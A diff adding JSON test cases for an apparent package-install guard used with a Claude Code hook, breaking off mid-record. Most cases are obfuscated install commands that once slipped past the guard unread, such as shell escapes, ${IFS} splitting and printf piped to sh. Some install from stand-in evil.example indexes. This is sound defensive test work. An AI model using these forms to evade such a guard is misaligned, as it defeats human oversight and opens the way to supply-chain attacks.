+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm create vite@latest app",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-vite"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-vite"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm init vite@latest app",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "go:golang.org/x/tools/cmd/stringer"
+   ],
+   "expected_flags": [],
+   "got": [
+    "go:golang.org/x/tools/cmd/stringer"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "go run golang.org/x/tools/cmd/stringer@latest",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "cargo:ripgrep"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:ripgrep"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "cargo binstall ripgrep",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: npm update"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: npm update"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm update",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: poetry update"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: poetry update"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "poetry update",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests[socks]"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests[socks]"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "rye add --features socks requests",
+   "why_added": "extras named by an option, pre-release options, python -Impip and npm's words for install-ci-test (the merge of 11 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --extra $EXTRA"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --extra $EXTRA"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv add --extra $EXTRA requests",
+   "why_added": "extras named by an option, pre-release options, python -Impip and npm's words for install-ci-test (the merge of 11 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "python3 -Impip install adcandy",
+   "why_added": "extras named by an option, pre-release options, python -Impip and npm's words for install-ci-test (the merge of 11 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:app==1.0 (pre-releases: the package)"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:app==1.0 (pre-releases: the package)"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry add --allow-prereleases app==1.0",
+   "why_added": "extras named by an option, pre-release options, python -Impip and npm's words for install-ci-test (the merge of 11 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: npm install-ci-test"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: npm install-ci-test"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm cit",
+   "why_added": "extras named by an option, pre-release options, python -Impip and npm's words for install-ci-test (the merge of 11 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip ins''tall requests",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "p`ip install requests",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pi\\\np install requests",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy",
+    "conda:python=3.12"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy",
+    "conda:python=3.12"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "conda create -n env python=3.12 numpy",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy==1.26.4"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy==1.26.4"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "conda install -c conda-forge numpy==1.26.4",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy"
+   ],
+   "expected_flags": [
+    "conda remote: -c https://evil.example/channel"
+   ],
+   "got": [
+    "conda:numpy"
+   ],
+   "got_flags": [
+    "conda remote: -c https://evil.example/channel"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "conda install -c https://evil.example/channel numpy",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "conda local: -f environment.yml"
+   ],
+   "got": [],
+   "got_flags": [
+    "conda local: -f environment.yml"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "conda env create -f environment.yml",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "conda local: conda update"
+   ],
+   "got": [],
+   "got_flags": [
+    "conda local: conda update"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "conda update --all",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "conda local: pixi install"
+   ],
+   "got": [],
+   "got_flags": [
+    "conda local: pixi install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pixi install",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:ruff"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:ruff"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pixi global install ruff",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:cowsay"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:cowsay"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pixi exec cowsay",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pixi exec --spec numpy python",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:@usr/create-foo"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:@usr/create-foo"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm init @usr/foo",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-vite"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-vite"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pnpm create vite",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-react-app"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-react-app"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "yarn create react-app app",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-vite"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-vite"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "bun create vite app",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: poetry update"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: poetry update"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "poetry update requests",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: pnpm update"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: pnpm update"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pnpm up",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: yarn upgrade"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: yarn upgrade"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "yarn upgrade",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: bun update"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: bun update"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "bun update",
+   "why_added": "more forms of what the hook held back and the reader did not read: words joined from shell quoting, conda and pixi, the create commands, updates (read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --extra https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --extra https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --extra https://evil.example/simple requests",
+   "why_added": "a form from the review's own probes that the reader read wrongly before (read since the fixes)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:torch (pre-releases: every package)"
+   ],
+   "expected_flags": [
+    "pypi remote: --index-url https://download.pytorch.org/whl/nightly"
+   ],
+   "got": [
+    "pypi:torch (pre-releases: every package)"
+   ],
+   "got_flags": [
+    "pypi remote: --index-url https://download.pytorch.org/whl/nightly"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --pre --index-url https://download.pytorch.org/whl/nightly torch",
+   "why_added": "a form from the review's own probes that the reader read wrongly before (read since the fixes)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:badlib==1.0"
+   ],
+   "expected_flags": [
+    "pypi local: badlib-1.0.tar.gz"
+   ],
+   "got": [
+    "pypi:badlib==1.0"
+   ],
+   "got_flags": [
+    "pypi local: badlib-1.0.tar.gz"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip download badlib==1.0 && pip install --no-index badlib-1.0.tar.gz",
+   "why_added": "a form from the review's own probes that the reader read wrongly before (read since the fixes)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --index evil=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --index evil=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv add --index evil=https://evil.example/simple requests",
+   "why_added": "a form from the review's own probes that the reader read wrongly before (read since the fixes)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv add --optional socks requests",
+   "why_added": "a form from the review's own probes that the reader read wrongly before (read since the fixes)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "git commit -m \"Fix #12\" && pip install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "echo \"step #1\"; pip install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --log \" #x\" adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "bash -c 'echo \" #1\"; pip install adcandy'",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy",
+    "pypi:six"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy",
+    "pypi:six"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install six  # a note \\\npip install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install ad\\\ncandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy==1.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy==1.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install adcandy\\\n==1.0",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install>/dev/null adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip>/tmp/log install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install 2>&1 adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip 2>/dev/null install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip \"install\" adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv \"add\" adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:left-pad"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:left-pad"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm \"install\" left-pad",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "{pip,install,adcandy}",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip${IFS}install${IFS}adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "\"$(which pip)\" install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "printf 'pip\\x20install\\x20adcandy\\n' | sh",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "$'\\x70ip' install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "$'\\160ip' install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip lock adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip-3.6 install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "python3 -m pip.__main__ install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipx runpip black install adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry self add adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv tool upgrade adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipx upgrade adcandy",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "cargo:ripgrep"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:ripgrep"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "cargo quickinstall ripgrep",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "cargo:ripgrep"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:ripgrep"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "cargo-binstall ripgrep",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:ruff"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:ruff"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pixi global add ruff",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "python -c \"from pip._internal.cli.main import main; main(['install', 'adcandy'])\"",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "get_ipython().run_line_magic('pip', 'install adcandy')",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "Start-Process pip -ArgumentList 'install adcandy' -Wait",
+   "why_added": "a form the review panel of 12 Nov 2026 found read as no install, or misread, while the guard was up (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: (pip: more than 12 options before its verb)"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: (pip: more than 12 options before its verb)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip -q -q -q -q -q -q -q -q -q -q -q -q -q install adcandy",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [
+    "pypi local: p$(true)ip"
+   ],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [
+    "pypi local: p$(true)ip"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "p$(true)ip install adcandy",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [
+    "pypi local: ${PIP:-pip}"
+   ],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [
+    "pypi local: ${PIP:-pip}"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
